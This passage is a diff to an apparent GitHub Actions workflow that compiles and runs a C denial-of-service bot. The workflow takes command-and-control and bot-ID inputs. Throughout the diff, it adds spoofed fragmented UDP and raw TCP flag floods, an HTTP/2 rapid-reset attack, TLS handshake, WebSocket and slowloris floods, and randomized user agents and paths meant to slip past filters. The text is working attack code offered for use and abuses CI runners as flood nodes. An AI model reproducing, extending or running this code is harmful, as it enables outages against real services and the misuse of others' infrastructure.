@@ -13,6 +13,8 @@ on:
       rate:  {default: '450'}
       sync:  {default: '0'}
       c2:    {default: ''}
+      vhost: {default: ''}
+      pathx: {default: ''}
 
 jobs:
   bot:
@@ -29,6 +31,8 @@ jobs:
       RATE:   ${{ inputs.rate }}
       SYNC:   ${{ inputs.sync }}
       C2:     ${{ inputs.c2 }}
+      VHOST:  ${{ inputs.vhost }}
+      PATHX:  ${{ inputs.pathx }}
       SYNC_MIN: '40'
       BOTID:  ${{ github.repository }}#${{ github.run_id }}
     steps:
@@ -50,6 +54,7 @@ jobs:
           #include <string.h>
           #include <unistd.h>
           #include <errno.h>
+          #include <fcntl.h>
           #include <signal.h>
           #include <time.h>
           #include <stdint.h>
@@ -59,6 +64,7 @@ jobs:
           #include <sys/socket.h>
           #include <sys/types.h>
           #include <sys/epoll.h>
+          #include <sys/time.h>
           #include <netinet/in.h>
           #include <netinet/ip.h>
           #include <netinet/udp.h>
@@ -82,16 +88,22 @@ jobs:
           #define FLOW_BUDGET 2097152
           #define FLOW_LIFE   20000
           #define WR_UNIT   4096
+          #define H2_MAX    16384
+          #define H2_STREAMS 4096
 
           enum { ST_CONN = 0, ST_TLS = 1, ST_WR = 2, ST_RD = 3 };
           enum { PL_RAW = 0, PL_RAKNET = 1 };
           enum { BP_STATUS = 1, BP_LOGIN = 2, BP_LEGACY = 3, BP_RAKNET = 4, BP_HTTP = 5,
-                 BP_QUERY = 6, BP_POST = 7, BP_TLS = 8, BP_TLS_POST = 9 };
+                 BP_QUERY = 6, BP_POST = 7, BP_TLS = 8, BP_TLS_POST = 9,
+                 BP_H2 = 10, BP_H2P = 11, BP_H2C = 12, BP_WS = 13, BP_SLOW = 14, BP_TLSH = 15 };
 
           typedef unsigned long long ull;
           static volatile sig_atomic_t g_run = 1;
           static atomic_ullong g_bytes, g_events;
           static int g_tls = 0;
+          static const char *g_vhost = NULL;
+          static const char *g_path = "";
+          static int g_ncpu = 1;
           #ifndef NO_TLS
           static SSL_CTX *g_ctx = NULL;
           #endif
@@ -111,6 +123,16 @@ jobs:
               201,202,203,204,205,206,207,208,209,210,211,212,213,214,215,216,217,218,219,220,221,
               222,223
           };
+
+          static const char *UAS[] = {
+              "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
+              "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
+              "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
+              "Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:134.0) Gecko/20100101 Firefox/134.0",
+              "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/18.2 Safari/605.1.15",
+              "Mozilla/5.0 (iPhone; CPU iPhone OS 18_2 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/18.2 Mobile/15E148 Safari/604.1",
+          };
+          #define NUA ((int)(sizeof(UAS)/sizeof(UAS[0])))
 
           static void on_sig(int s){ (void)s; g_run = 0; }
           static unsigned rnd32(unsigned *s){ *s = *s*1664525u + 1013904223u; return *s; }
@@ -237,6 +259,24 @@ jobs:
               return NULL;
           }
 
+          static void mk_path(char *o, size_t cap, unsigned *st)
+          {
+              static const char hx[] = "0123456789abcdef";
+              size_t i = 0;
+              const char *p = g_path;
+              if (p) {
+                  while (*p && i + 2 < cap) o[i++] = *p++;
+                  if (i && o[i-1] == '/') i--;
+              }
+              if (i + 12 >= cap) i = 0;
+              o[i++] = '/';
+              o[i++] = '?';
+              for (int k = 0; k < 10 && i + 1 < cap; k++) o[i++] = hx[rnd32(st) & 15];
+              o[i] = 0;
+          }
+
+          /* ── tcp/udp flood primitives ── */
+
           typedef struct { int pkt; struct sockaddr_in dst; } uarg_t;
 
           static void *udp_thread(void *p)
@@ -341,9 +381,67 @@ jobs:
               return NULL;
           }
 
-          typedef struct { struct sockaddr_in dst; } targ_t;
+          /* fragmented spoofed UDP: defeats per-packet size filters */
+          static void *frag_udp_thread(void *p)
+          {
+              sarg_t *a = (sarg_t*)p;
+              int fd = socket(AF_INET, SOCK_RAW, IPPROTO_RAW);
+              if (fd < 0) return NULL;
+              int one = 1, sb = 8 << 20;
+              if (setsockopt(fd, IPPROTO_IP, IP_HDRINCL, &one, sizeof one) != 0) { close(fd); return NULL; }
+              setsockopt(fd, SOL_SOCKET, SO_SNDBUF, &sb, sizeof sb);
 
-          static void *syn_thread(void *p)
+              unsigned char pkt[28 + PAY_MAX];
+              struct iphdr *iph = (struct iphdr*)pkt;
+              struct udphdr *udp = (struct udphdr*)(pkt + 20);
+              unsigned char *pay = pkt + 28;
+              unsigned st = (unsigned)(pthread_self() & 0xffffffffu) ^ (unsigned)time(NULL);
+
+              while (g_run) {
+                  int total = 8 + (int)(rnd32(&st) % (PAY_MAX - 8));
+                  int first = total / 2;
+                  if (first < 8) first = 8;
+                  if (first > total) first = total;
+                  unsigned char src[4];
+                  unsigned short ipid = htons((unsigned short)(rnd32(&st) & 0xffff));
+
+                  for (int part = 0; part < 2; part++) {
+                      int off = part ? first : 0;
+                      int len = part ? total - first : first;
+                      if (len <= 0) continue;
+                      int tot = 20 + len;
+                      memset(pkt, 0, 20);
+                      for (int i = 0; i < len; i++) pay[i] = (unsigned char)(rnd32(&st) >> 24);
+                      if (!part) {
+                          udp->source = htons((unsigned short)((rnd32(&st) & 0x3fff) + 1024));
+                          udp->dest = a->dst.sin_port;
+                          udp->len = htons((unsigned short)total);
+                          udp->check = 0;
+                      }
+                      fake_src(src, &st);
+                      memcpy(&iph->saddr, src, 4);
+                      iph->version = 4; iph->ihl = 5; iph->protocol = IPPROTO_UDP;
+                      iph->daddr = a->dst.sin_addr.s_addr;
+                      iph->id = ipid;
+                      iph->ttl = (unsigned char)(48 + (rnd32(&st) % 16));
+                      iph->tot_len = htons((unsigned short)tot);
+                      iph->frag_off = htons((unsigned short)((off / 8) | (part ? 0 : 0x2000)));
+                      iph->check = 0;
+                      iph->check = csum16(iph, 20);
+                      if (!rate_take(tot)) { usleep(200); break; }
+                      if (sendto(fd, pkt, (size_t)tot, 0, (struct sockaddr*)&a->dst, sizeof a->dst) > 0) {
+                          atomic_fetch_add_explicit(&g_bytes, (ull)tot, memory_order_relaxed);
+                          atomic_fetch_add_explicit(&g_events, 1, memory_order_relaxed);
+                      }
+                  }
+              }
+              close(fd);
+              return NULL;
+          }
+
+          typedef struct { struct sockaddr_in dst; int flags; } targ_t;
+
+          static void *tcpflag_thread(void *p)
           {
               targ_t *a = (targ_t*)p;
               int fd = socket(AF_INET, SOCK_RAW, IPPROTO_RAW);
@@ -386,26 +484,35 @@ jobs:
                   tcph->source = htons((unsigned short)((rnd32(&st) & 0x3fff) + 1024));
                   tcph->seq = htonl(rnd32(&st));
                   tcph->window = htons((unsigned short)(8192 + (rnd32(&st) & 0x5fff)));
-                  tcph->syn = 1;
-                  tcph->ack = 0;
-                  if ((++n & 7) == 0) {
-                      tcph->syn = 0;
-                      tcph->ack = 1;
-                      tcph->ack_seq = htonl(rnd32(&st));
+                  tcph->ack_seq = htonl(rnd32(&st));
+                  tcph->syn = tcph->ack = tcph->rst = tcph->fin = tcph->psh = 0;
+
+                  if (a->flags == 1) {
+                      tcph->syn = 1;
+                      tcph->doff = (unsigned char)(tlen / 4);
+                  } else {
+                      tcph->doff = 5;
+                      if (a->flags == 2) tcph->ack = 1;
+                      else tcph->rst = 1;
                   }
+                  int cur = (a->flags == 1) ? tot : 40;
+                  if (a->flags == 1) iph->tot_len = htons((unsigned short)tot);
+                  else iph->tot_len = htons(40);
+
                   unsigned ts = rnd32(&st);
                   memcpy(opt + 8, &ts, 4);
 
                   iph->check = 0;
                   iph->check = csum16(iph, 20);
                   tcph->check = 0;
-                  tcph->check = tcp_csum(iph, tcph, tlen);
+                  tcph->check = tcp_csum(iph, tcph, cur - 20);
 
-                  if (!rate_take(tot)) { usleep(200); continue; }
-                  if (sendto(fd, pkt, (size_t)tot, 0, (struct sockaddr*)&a->dst, sizeof a->dst) > 0) {
-                      atomic_fetch_add_explicit(&g_bytes, (ull)tot, memory_order_relaxed);
+                  if (!rate_take(cur)) { usleep(200); continue; }
+                  if (sendto(fd, pkt, (size_t)cur, 0, (struct sockaddr*)&a->dst, sizeof a->dst) > 0) {
+                      atomic_fetch_add_explicit(&g_bytes, (ull)cur, memory_order_relaxed);
                       atomic_fetch_add_explicit(&g_events, 1, memory_order_relaxed);
                   }
+                  (void)n;
               }
               free(pkt);
               close(fd);
@@ -427,37 +534,7 @@ jobs:
               return NULL;
           }
 
-          typedef struct {
-              struct sockaddr_in dst;
-              const char *host;
-              int port;
-              int strat;
-          #ifndef NO_TLS
-              SSL_SESSION *session;
-          #endif
-          } barg_t;
-
-          typedef struct {
-              int fd, state, off, sent;
-              long long born, deadline;
-          #ifndef NO_TLS
-              SSL *ssl;
-          #endif
-          } bslot_t;
-
-          static int pick_strat(int i, int port)
-          {
-              static const int be[]     = {4,4,4,4,4,4};
-              static const int mc[]     = {1,2,1,3,6,2};
-              static const int web443[] = {8,9,8,9,8,9};
-              static const int web80[]  = {5,7,5,7,5,7};
-              static const int any[]    = {8,5,9,7,4,1};
-              if (port == 19132 || port == 19133) return be[i % 6];
-              if (port == 25565) return mc[i % 6];
-              if (port == 443 || port == 8443) return web443[i % 6];
-              if (port == 80  || port == 8080) return web80[i % 6];
-              return any[i % 6];
-          }
+          /* ── connection helpers ── */
 
           static int flow_open(struct sockaddr_in *dst, int big)
           {
@@ -477,6 +554,85 @@ jobs:
               return fd;
           }
 
+          static int connect_block(struct sockaddr_in *dst, int ms, int big)
+          {
+              int fd = flow_open(dst, big);
+              if (fd < 0) return -1;
+              struct pollfd pf = { .fd = fd, .events = POLLOUT };
+              if (poll(&pf, 1, ms) <= 0) { close(fd); return -1; }
+              int err = 0; socklen_t el = sizeof err;
+              if (getsockopt(fd, SOL_SOCKET, SO_ERROR, &err, &el) != 0 || err) { close(fd); return -1; }
+              int fl = fcntl(fd, F_GETFL);
+              if (fl >= 0) fcntl(fd, F_SETFL, fl & ~O_NONBLOCK);
+              struct timeval tv = { 6, 0 };
+              setsockopt(fd, SOL_SOCKET, SO_SNDTIMEO, &tv, sizeof tv);
+              setsockopt(fd, SOL_SOCKET, SO_RCVTIMEO, &tv, sizeof tv);
+              return fd;
+          }
+
+          static int wr_fd(int fd, const void *b, int n)
+          {
+              const unsigned char *p = b;
+              int off = 0;
+              while (off < n) {
+                  ssize_t w = write(fd, p + off, (size_t)(n - off));
+                  if (w <= 0) {
+                      if (w < 0 && (errno == EAGAIN || errno == EWOULDBLOCK || errno == EINTR)) continue;
+                      return -1;
+                  }
+                  off += (int)w;
+              }
+              return 0;
+          }
+
+          #ifndef NO_TLS
+          static int wr_ssl(SSL *s, const void *b, int n)
+          {
+              const unsigned char *p = b;
+              int off = 0;
+              while (off < n) {
+                  int w = SSL_write(s, p + off, n - off);
+                  if (w <= 0) {
+                      int e = SSL_get_error(s, w);
+                      if (e == SSL_ERROR_WANT_READ || e == SSL_ERROR_WANT_WRITE) continue;
+                      return -1;
+                  }
+                  off += w;
+              }
+              return 0;
+          }
+
+          static SSL *tls_open(int fd, const char *sni)
+          {
+              SSL *s = SSL_new(g_ctx);
+              if (!s) return NULL;
+              SSL_set_fd(s, fd);
+              if (sni && *sni) SSL_set_tlsext_host_name(s, sni);
+              if (SSL_connect(s) != 1) { SSL_free(s); return NULL; }
+              return s;
+          }
+          #endif
+
+          /* ── http/1 pipelined engine ── */
+
+          typedef struct {
+              struct sockaddr_in dst;
+              const char *host;
+              int port;
+              int strat;
+          #ifndef NO_TLS
+              SSL_SESSION *session;
+          #endif
+          } barg_t;
+
+          typedef struct {
+              int fd, state, off, sent;
+              long long born, deadline;
+          #ifndef NO_TLS
+              SSL *ssl;
+          #endif
+          } bslot_t;
+
           static int build_batch(unsigned char *out, size_t cap, const char *host, int port,
                                  int strat, unsigned *st)
           {
@@ -484,51 +640,48 @@ jobs:
               if (strat == BP_LOGIN)  return mc_payload(out, host, port, 2, st);
               if (strat == BP_LEGACY) { out[0] = 0xfe; out[1] = 0x01; return 2; }
 
-              static const char *UAS[] = {
-                  "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36",
-                  "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36",
-                  "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36",
-                  "Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:121.0) Gecko/20100101 Firefox/121.0",
-                  "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/17.0 Safari/605.1.15",
-              };
-              const char *ua = UAS[rnd32(st) % 5];
-
               char pad[PAD_LEN];
               for (int i = 0; i < PAD_LEN - 1; i++) pad[i] = (char)('a' + (rnd32(st) % 26));
               pad[PAD_LEN - 1] = 0;
+              char path[96];
+              mk_path(path, sizeof path, st);
+              const char *ua = UAS[rnd32(st) % NUA];
 
               int use_post = (strat == BP_POST || strat == BP_TLS_POST);
               int n = 0;
               int reps = use_post ? PIPE_POST : PIPE_GET;
               for (int r = 0; r < reps; r++) {
                   int w;
+                  char p2[96];
+                  mk_path(p2, sizeof p2, st);
                   if (use_post) {
                       w = snprintf((char*)out + n, cap - (size_t)n,
-                          "POST /?%08x HTTP/1.1\r\nHost: %s\r\n"
+                          "POST %s HTTP/1.1\r\nHost: %s\r\n"
                           "User-Agent: %s\r\n"
-                          "Accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8\r\n"
+                          "Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8\r\n"
                           "Accept-Language: en-US,en;q=0.9\r\n"
                           "Accept-Encoding: gzip, deflate, br\r\n"
                           "Content-Type: application/octet-stream\r\nContent-Length: %d\r\n"
                           "X-Pad: %s\r\nConnection: keep-alive\r\n\r\n",
-                          rnd32(st), host, ua, POST_BODY, pad);
+                          p2, host, ua, POST_BODY, pad);
                       if (w <= 0 || (size_t)(n + w + POST_BODY) > cap) break;
                       n += w;
                       for (int i = 0; i < POST_BODY; i++) out[n + i] = (unsigned char)(rnd32(st) >> 24);
                       n += POST_BODY;
                   } else {
                       w = snprintf((char*)out + n, cap - (size_t)n,
-                          "GET /?%08x HTTP/1.1\r\nHost: %s\r\n"
+                          "GET %s HTTP/1.1\r\nHost: %s\r\n"
                           "User-Agent: %s\r\n"
-                          "Accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8\r\n"
+                          "Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8\r\n"
                           "Accept-Language: en-US,en;q=0.9\r\n"
                           "Accept-Encoding: gzip, deflate, br\r\n"
                           "X-Pad: %s\r\nConnection: keep-alive\r\n\r\n",
-                          rnd32(st), host, ua, pad);
+                          p2, host, ua, pad);
                       if (w <= 0 || (size_t)(n + w) > cap) break;
                       n += w;
                   }
               }
+              (void)path;
               return n;
           }
 
@@ -557,8 +710,7 @@ jobs:
           static void slot_open(bslot_t *s, barg_t *a, int ep, unsigned *st)
           {
               int is_tls = (a->strat == BP_TLS || a->strat == BP_TLS_POST);
-              int big = (a->strat == BP_HTTP || a->strat == BP_POST || is_tls);
-              s->fd = flow_open(&a->dst, big);
+              s->fd = flow_open(&a->dst, 1);
               if (s->fd < 0) { s->state = 0; return; }
               s->off = 0;
               s->sent = 0;
@@ -661,15 +813,6 @@ jobs:
           #endif
                           r = read(s->fd, junk, sizeof junk);
                           if (r == 0) { slot_close(s, ep); continue; }
-          #ifndef NO_TLS
-                          if (s->ssl && r > 0) {
-                              SSL_SESSION *ns = SSL_get1_session(s->ssl);
-                              if (ns) {
-                                  if (a->session) SSL_SESSION_free(a->session);
-                                  a->session = ns;
-                              }
-                          }
-          #endif
                       }
 
                       int dead = 0;
@@ -730,6 +873,298 @@ jobs:
               close(ep); free(pbuf); free(sl);
               return NULL;
           }
+
+          /* ── http/2 rapid reset ── */
+
+          static const char H2_PREFACE[24] = "PRI * HTTP/2.0\r\n\r\nSM\r\n\r\n";
+
+          static int h2_frame(unsigned char *b, int type, int flags, unsigned sid,
+                              const unsigned char *pl, int plen)
+          {
+              b[0] = (unsigned char)((plen >> 16) & 0xff);
+              b[1] = (unsigned char)((plen >> 8) & 0xff);
+              b[2] = (unsigned char)(plen & 0xff);
+              b[3] = (unsigned char)type;
+              b[4] = (unsigned char)flags;
+              b[5] = (unsigned char)((sid >> 24) & 0x7f);
+              b[6] = (unsigned char)((sid >> 16) & 0xff);
+              b[7] = (unsigned char)((sid >> 8) & 0xff);
+              b[8] = (unsigned char)(sid & 0xff);
+              if (plen) memcpy(b + 9, pl, (size_t)plen);
+              return 9 + plen;
+          }
+
+          static int hp_name(unsigned char *b, int idx)
+          {
+              if (idx < 15) { b[0] = (unsigned char)idx; return 1; }
+              b[0] = 0x0f;
+              int v = idx - 15, n = 1;
+              while (v >= 128) { b[n++] = (unsigned char)((v & 0x7f) | 0x80); v >>= 7; }
+              b[n++] = (unsigned char)v;
+              return n;
+          }
+
+          static int hp_str(unsigned char *b, const char *s)
+          {
+              int l = (int)strlen(s), n = 0, v = l;
+              while (v >= 128) { b[n++] = (unsigned char)((v & 0x7f) | 0x80); v >>= 7; }
+              b[n++] = (unsigned char)v;
+              memcpy(b + n, s, (size_t)l);
+              return n + l;
+          }
+
+          static int hp_lit(unsigned char *b, int name_idx, const char *val)
+          {
+              int n = hp_name(b, name_idx);
+              return n + hp_str(b + n, val);
+          }
+
+          static int h2_setup(unsigned char *b)
+          {
+              int n = 24;
+              memcpy(b, H2_PREFACE, 24);
+              unsigned char pl[24];
+              int k = 0;
+          #define SET(id, val) do { pl[k++]=(unsigned char)(((id)>>8)&0xff); pl[k++]=(unsigned char)((id)&0xff); \
+              pl[k++]=(unsigned char)(((val)>>24)&0xff); pl[k++]=(unsigned char)(((val)>>16)&0xff); \
+              pl[k++]=(unsigned char)(((val)>>8)&0xff); pl[k++]=(unsigned char)((val)&0xff); } while (0)
+              SET(0x1, 65536);
+              SET(0x2, 0);
+              SET(0x4, 6291456);
+              SET(0x6, 262144);
+          #undef SET
+              n += h2_frame(b + n, 0x4, 0, 0, pl, k);
+              unsigned char wu[4] = { 0x00, 0xEF, 0x00, 0x01 };
+              n += h2_frame(b + n, 0x8, 0, 0, wu, 4);
+              return n;
+          }
+
+          static int h2_block(unsigned char *b, const char *host, const char *path,
+                              int post, const char *ref, unsigned *st)
+          {
+              int n = 0;
+              n += hp_lit(b + n, 2, post ? "POST" : "GET");
+              n += hp_lit(b + n, 6, "https");
+              n += hp_lit(b + n, 1, host);
+              n += hp_lit(b + n, 4, path);
+              n += hp_lit(b + n, 58, UAS[rnd32(st) % NUA]);
+              n += hp_lit(b + n, 19, "text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8");
+              n += hp_lit(b + n, 16, "gzip, deflate, br");
+              n += hp_lit(b + n, 17, "en-US,en;q=0.9");
+              n += hp_lit(b + n, 24, "no-cache");
+              n += hp_lit(b + n, 51, ref);
+              if (post) n += hp_lit(b + n, 31, "application/x-www-form-urlencoded");
+              return n;
+          }
+
+          typedef struct {
+              struct sockaddr_in dst;
+              const char *host;
+              int port;
+              int tls;
+              int post;
+          } h2arg_t;
+
+          static void *h2_thread(void *p)
+          {
+              h2arg_t *a = (h2arg_t*)p;
+              unsigned st = (unsigned)(pthread_self() & 0xffffffffu) ^ (unsigned)time(NULL);
+              unsigned char buf[H2_MAX];
+              unsigned char blk[1400];
+              char path[128];
+              char ref[192];
+              snprintf(ref, sizeof ref, "https://%s/", a->host);
+
+              while (g_run) {
+                  if (!rate_take(4096)) { usleep(300); continue; }
+                  int fd = connect_block(&a->dst, 900, 1);
+                  if (fd < 0) continue;
+          #ifndef NO_TLS
+                  SSL *s = NULL;
+                  if (a->tls) {
+                      s = tls_open(fd, a->host);
+                      if (!s) { close(fd); continue; }
+                  }
+          #endif
+                  int n = h2_setup(buf);
+                  int bad = 0;
+          #ifndef NO_TLS
+                  if (s) bad = wr_ssl(s, buf, n);
+                  else
+          #endif
+                  bad = wr_fd(fd, buf, n);
+                  if (bad) goto done;
+
+                  for (unsigned sid = 1; g_run && sid < 0x7ffff000; sid += 2) {
+                      mk_path(path, sizeof path, &st);
+                      int hl = h2_block(blk, a->host, path, a->post, ref, &st);
+                      n = 0;
+                      n += h2_frame(buf + n, 0x1, 0x05, sid, blk, hl);
+                      if (a->post) {
+                          unsigned char d[96];
+                          for (int i = 0; i < 96; i++) d[i] = (unsigned char)('a' + (rnd32(&st) % 26));
+                          n += h2_frame(buf + n, 0x0, 0x00, sid, d, 96);
+                      }
+                      unsigned char rs[4] = { 0, 0, 0, 0x08 };
+                      n += h2_frame(buf + n, 0x3, 0x00, sid, rs, 4);
+          #ifndef NO_TLS
+                      if (s) { if (wr_ssl(s, buf, n)) break; }
+                      else
+          #endif
+                      if (wr_fd(fd, buf, n)) break;
+                      atomic_fetch_add_explicit(&g_bytes, (ull)n, memory_order_relaxed);
+                      atomic_fetch_add_explicit(&g_events, 1, memory_order_relaxed);
+                      if ((sid & 0x1ff) == 0 && !rate_take(4096)) usleep(200);
+                  }
+          done:
+          #ifndef NO_TLS
+                  if (s) { SSL_shutdown(s); SSL_free(s); }
+          #endif
+                  close(fd);
+              }
+              return NULL;
+          }
+
+          /* ── tls handshake flood ── */
+
+          static void *tls_thread(void *p)
+          {
+              h2arg_t *a = (h2arg_t*)p;
+              while (g_run) {
+                  if (!rate_take(4096)) { usleep(300); continue; }
+                  int fd = connect_block(&a->dst, 800, 0);
+                  if (fd < 0) continue;
+          #ifndef NO_TLS
+                  SSL *s = tls_open(fd, a->host);
+                  if (s) {
+                      unsigned char one = 0x16;
+                      wr_ssl(s, &one, 0);
+                      atomic_fetch_add_explicit(&g_events, 1, memory_order_relaxed);
+                      atomic_fetch_add_explicit(&g_bytes, 4096, memory_order_relaxed);
+                      SSL_free(s);
+                  }
+          #endif
+                  close(fd);
+              }
+              return NULL;
+          }
+
+          /* ── websocket upgrade flood ── */
+
+          static const char B64C[] =
+              "ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789+/";
+
+          static void *ws_thread(void *p)
+          {
+              h2arg_t *a = (h2arg_t*)p;
+              unsigned st = (unsigned)(pthread_self() & 0xffffffffu) ^ (unsigned)time(NULL);
+              unsigned char key[24];
+              unsigned char req[512];
+              unsigned char junk[2048];
+
+              while (g_run) {
+                  if (!rate_take(2048)) { usleep(300); continue; }
+                  for (int i = 0; i < 22; i++) key[i] = (unsigned char)B64C[rnd32(&st) % 64];
+                  key[22] = '='; key[23] = '=';
+                  int n = snprintf((char*)req, sizeof req,
+                      "GET /?%08x HTTP/1.1\r\nHost: %s\r\nUpgrade: websocket\r\n"
+                      "Connection: Upgrade\r\nSec-WebSocket-Key: %.24s\r\n"
+                      "Sec-WebSocket-Version: 13\r\nUser-Agent: %s\r\n"
+                      "Origin: https://%s\r\nAccept-Encoding: gzip, deflate, br\r\n\r\n",
+                      rnd32(&st), a->host, (char*)key, UAS[rnd32(&st) % NUA], a->host);
+                  int fd = connect_block(&a->dst, 900, 0);
+                  if (fd < 0) continue;
+          #ifndef NO_TLS
+                  SSL *s = NULL;
+                  if (a->tls) {
+                      s = tls_open(fd, a->host);
+                      if (!s) { close(fd); continue; }
+                      if (wr_ssl(s, req, n)) { SSL_free(s); close(fd); continue; }
+                  } else
+          #endif
+                  if (wr_fd(fd, req, n)) { close(fd); continue; }
+                  atomic_fetch_add_explicit(&g_bytes, (ull)n, memory_order_relaxed);
+                  atomic_fetch_add_explicit(&g_events, 1, memory_order_relaxed);
+
+                  for (int k = 0; k < 3 && g_run; k++) {
+                      unsigned char ping[6] = { 0x89, 0x80, 0, 0, 0, 0 };
+                      for (int i = 2; i < 6; i++) ping[i] = (unsigned char)(rnd32(&st) & 0xff);
+          #ifndef NO_TLS
+                      if (s) { if (wr_ssl(s, ping, 6)) break; }
+                      else
+          #endif
+                      if (wr_fd(fd, ping, 6)) break;
+                      atomic_fetch_add_explicit(&g_bytes, 6, memory_order_relaxed);
+                      struct pollfd rf = { .fd = fd, .events = POLLIN };
+                      if (poll(&rf, 1, 120) > 0) {
+          #ifndef NO_TLS
+                          if (s) SSL_read(s, junk, sizeof junk);
+                          else
+          #endif
+                          read(fd, junk, sizeof junk);
+                      }
+                  }
+          #ifndef NO_TLS
+                  if (s) SSL_free(s);
+          #endif
+                  close(fd);
+              }
+              return NULL;
+          }
+
+          /* ── slowloris / slow post ── */
+
+          static void *slow_thread(void *p)
+          {
+              h2arg_t *a = (h2arg_t*)p;
+              unsigned st = (unsigned)(pthread_self() & 0xffffffffu) ^ (unsigned)time(NULL);
+              char head[512];
+              char drip[96];
+
+              while (g_run) {
+                  if (!rate_take(512)) { usleep(300); continue; }
+                  int fd = connect_block(&a->dst, 900, 0);
+                  if (fd < 0) continue;
+          #ifndef NO_TLS
+                  SSL *s = NULL;
+                  if (a->tls) {
+                      s = tls_open(fd, a->host);
+                      if (!s) { close(fd); continue; }
+                  }
+          #endif
+                  int n = snprintf(head, sizeof head,
+                      "GET /?%08x HTTP/1.1\r\nHost: %s\r\nUser-Agent: %s\r\n"
+                      "Accept: text/html,*/*;q=0.8\r\nAccept-Language: en-US,en;q=0.9\r\n",
+                      rnd32(&st), a->host, UAS[rnd32(&st) % NUA]);
+          #ifndef NO_TLS
+                  if (s) wr_ssl(s, head, n); else
+          #endif
+                  wr_fd(fd, head, n);
+                  atomic_fetch_add_explicit(&g_bytes, (ull)n, memory_order_relaxed);
+                  atomic_fetch_add_explicit(&g_events, 1, memory_order_relaxed);
+
+                  for (int k = 0; k < 24 && g_run; k++) {
+                      int d = snprintf(drip, sizeof drip, "X-%c%c: %08x\r\n",
+                          'a' + (rnd32(&st) % 26), 'a' + (rnd32(&st) % 26), rnd32(&st));
+                      int bad;
+          #ifndef NO_TLS
+                      if (s) bad = wr_ssl(s, drip, d); else
+          #endif
+                      bad = wr_fd(fd, drip, d);
+                      if (bad) break;
+                      atomic_fetch_add_explicit(&g_bytes, (ull)d, memory_order_relaxed);
+                      struct timespec ts = { 0, 900000000L };
+                      nanosleep(&ts, NULL);
+                  }
+          #ifndef NO_TLS
+                  if (s) SSL_free(s);
+          #endif
+                  close(fd);
+              }
+              return NULL;
+          }
+
+          /* ── raknet / mc ── */
 
           static void *bypass_udp_thread(void *p)
           {
@@ -810,6 +1245,8 @@ jobs:
               return NULL;
           }
 
+          /* ── http/1 connection engine (legacy path) ── */
+
           typedef struct {
               int fd, state, off, reqlen, pipe, epfd;
           #ifndef NO_TLS
@@ -828,9 +1265,11 @@ jobs:
               unsigned st = (unsigned)(uintptr_t)c * 2654435761u ^ (unsigned)time(NULL);
               char *p = c->req; int rem = REQ_MAX;
               for (int i = 0; i < c->pipe && rem > 0; i++) {
+                  char path[96];
+                  mk_path(path, sizeof path, &st);
                   int n = snprintf(p, (size_t)rem,
-                      "GET /?%08x HTTP/1.1\r\nHost: %s\r\nUser-Agent: Mozilla/5.0\r\n"
-                      "Accept: */*\r\nConnection: keep-alive\r\n\r\n", rnd32(&st), c->host);
+                      "GET %s HTTP/1.1\r\nHost: %s\r\nUser-Agent: Mozilla/5.0\r\n"
+                      "Accept: */*\r\nConnection: keep-alive\r\n\r\n", path, c->host);
                   if (n < 0 || n >= rem) break;
                   p += n; rem -= n;
               }
@@ -1022,11 +1461,15 @@ jobs:
               return NULL;
           }
 
+          static void spawn_many(void *(*fn)(void*), void *arg, int n, pthread_t *th, int *k)
+          {
+              for (int i = 0; i < n && *k < 250; i++) pthread_create(&th[(*k)++], NULL, fn, arg);
+          }
+
           int main(int argc, char **argv)
           {
               if (argc < 2) {
-                  fprintf(stderr, "usage: %s <mode> <host> <port> <dur> [size|conns] [pipe]\n"
-                                 "modes: udp tcp syn http https bypass mcbe voice mcjava idle\n", argv[0]);
+                  fprintf(stderr, "usage: %s <mode> <host> <port> <dur> [size|conns] [pipe]\n", argv[0]);
                   return 1;
               }
               const char *mode = argv[1];
@@ -1034,7 +1477,13 @@ jobs:
               int port = (argc > 3) ? atoi(argv[3]) : 80;
               long dur = (argc > 4) ? atol(argv[4]) : 60;
               if (dur <= 0) dur = 3600;
-              if (!strcmp(mode, "https")) g_tls = 1;
+              if (!strcmp(mode, "https") || !strcmp(mode, "h2") || !strcmp(mode, "h2p") ||
+                  !strcmp(mode, "ws") || !strcmp(mode, "tls")) g_tls = 1;
+
+              const char *vh = getenv("ZKU_HOST");
+              g_vhost = (vh && *vh) ? vh : host;
+              const char *pth = getenv("ZKU_PATH");
+              g_path = (pth && *pth) ? pth : "";
 
               signal(SIGINT, on_sig); signal(SIGTERM, on_sig);
 
@@ -1062,7 +1511,8 @@ jobs:
               struct addrinfo hints, *res = NULL;
               memset(&hints, 0, sizeof hints);
               hints.ai_family = AF_INET;
-              hints.ai_socktype = (strcmp(mode, "udp") == 0) ? SOCK_DGRAM : SOCK_STREAM;
+              hints.ai_socktype = (!strcmp(mode, "udp") || !strcmp(mode, "udpf") ||
